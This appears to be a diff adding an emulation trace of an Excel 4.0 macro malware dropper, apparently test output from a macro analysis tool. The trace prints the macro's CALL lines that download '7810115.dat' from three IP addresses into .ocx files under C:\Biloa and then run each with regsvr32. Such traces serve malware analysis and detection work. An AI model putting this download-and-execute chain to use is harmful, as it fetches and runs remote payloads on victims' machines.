@@ -1,0 +1,36 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: kotes1!G1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: kotes1!G1
+XLM:G7                                           , FullEvaluation    , false
+XLM:G8                                           , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Biloa",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Biloa",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:G25                                          , FullEvaluation    , GOTO(kotes!F17)
+XLM:F22                                          , FullEvaluation    , false
+XLM:F25                                          , FullEvaluation    , GOTO(kotes1!G34)
+XLM:G38                                          , FullEvaluation    , GOTO(kotes2!G8)
+XLM:G11                                          , FullEvaluation    , 7810115
+XLM:G19                                          , FullEvaluation    , GOTO(kotes6!H8)
+XLM:H15                                          , FullEvaluation    , GOTO(kotes8!K18)
+XLM:K26                                          , FullEvaluation    , GOTO(kotes7!G18)
+XLM:G21                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://101.99.95.190/7810115.dat","C:\Biloa\Dopaters1.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://101.99.95.190/7810115.dat","C:\Biloa\Dopaters1.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G22                                          , FullEvaluation    , GOTO(kotes9!D11)
+XLM:D14                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://146.70.81.64/7810115.dat","C:\Biloa\Dopaters2.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://146.70.81.64/7810115.dat","C:\Biloa\Dopaters2.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:D17                                          , FullEvaluation    , GOTO(kotes10!F14)
+XLM:F17                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://190.14.37.12/7810115.dat","C:\Biloa\Dopaters3.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://190.14.37.12/7810115.dat","C:\Biloa\Dopaters3.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:F20                                          , FullEvaluation    , GOTO(kotes7!G24)
+XLM:G26                                          , FullEvaluation    , GOTO(kotes5!H13)
+XLM:H15                                          , FullEvaluation    , GOTO(kotes11!H10)
+XLM:H20                                          , FullEvaluation    , GOTO(kotes5!H20)
+XLM:H22                                          , FullEvaluation    , GOTO(kotes2!G21)
+XLM:G22                                          , HostAction        , EXEC("regsvr32  C:\Biloa\Dopaters1.ocx")
+XLM:G23                                          , FullEvaluation    , GOTO(kotes3!F20)
+XLM:F22                                          , HostAction        , EXEC("regsvr32 C:\Biloa\Dopaters2.ocx")
+XLM:F24                                          , FullEvaluation    , GOTO(kotes4!E10)
+XLM:E12                                          , HostAction        , EXEC("regsvr32 C:\Biloa\Dopaters3.ocx")
+XLM:E14                                          , FullEvaluation    , GOTO(kotes2!G25)
+XLM:G26                                          , FullEvaluation    , GOTO(kotes5!H24)
+XLM:H29                                          , FullEvaluation    , GOTO(kotes2!G29)
+XLM:G30                                          , FullEvaluation    , RETURN()
